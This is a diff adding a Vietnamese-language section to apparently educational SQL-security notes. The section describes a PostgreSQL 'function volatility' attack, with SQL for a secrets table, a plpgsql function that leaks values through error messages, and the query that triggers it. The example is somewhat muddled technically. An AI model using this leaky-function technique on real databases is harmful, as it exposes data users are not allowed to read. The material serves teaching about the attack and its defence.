@@ -248,6 +248,43 @@ Kẻ tấn công tạo một hàm trùng tên với hàm hệ thống (ví dụ 
 Khi ứng dụng gọi SELECT upper(name) ..., hàm độc hại sẽ được thực thi thay vì hàm chuẩn.
 </pre>
 
+Kỹ thuật khai thác Function Volatility
+<pre>
+một dạng tấn công nhắm vào bộ tối ưu hóa truy vấn (Query Optimizer) của PostgreSQL
+
+-- Bảng chứa bí mật
+CREATE TABLE secrets (
+    id int,
+    owner text,
+    data text -- Ví dụ: 'Số thẻ tín dụng của Admin'
+);
+
+-- Dữ liệu mẫu
+INSERT INTO secrets VALUES (1, 'admin', '4111-2222-3333-4444');
+INSERT INTO secrets VALUES (2, 'bob', 'Sổ hộ khẩu của Bob');
+
+Hàm độc hại của kẻ tấn công
+CREATE OR REPLACE FUNCTION leak_data(input_text text) 
+RETURNS boolean AS $$
+BEGIN
+    -- Ép kiểu dữ liệu để gây ra lỗi chứa nội dung của input_text
+    RAISE EXCEPTION 'Dữ liệu bị rò rỉ là: %', input_text;
+    RETURN true;
+END;
+$$ LANGUAGE plpgsql VOLATILE; -- Đánh dấu là VOLATILE
+
+Kẻ tấn công chạy lệnh:
+SELECT * FROM secrets 
+WHERE owner = 'admin'  -- (1) Điều kiện lọc quyền (Security Barrier)
+AND leak_data(data);   -- (2) Hàm độc hại của kẻ tấn công
+
+Nếu Optimizer cho rằng hàm leak_data "rẻ" hơn hoặc vì lý do tối ưu hóa luồng dữ liệu
+- nó có thể quyết định chạy leak_data(data) trên tất cả các dòng của bảng secrets trước khi lọc theo owner.
+- Kết quả: Ngay khi Parser chạm đến dòng của admin, hàm leak_data được thực thi, và hệ thống tung ra lỗi:
+ERROR: Dữ liệu bị rò rỉ là: 4111-2222-3333-4444
+- Hậu quả: Bob đã lấy được dữ liệu của Admin dù không có quyền truy cập, thông qua thông báo lỗi của hệ thống.
+</pre>
+
 ## Kỹ thuật phòng chống SQL Injection
 
 **Sử dụng Prepared Statements**
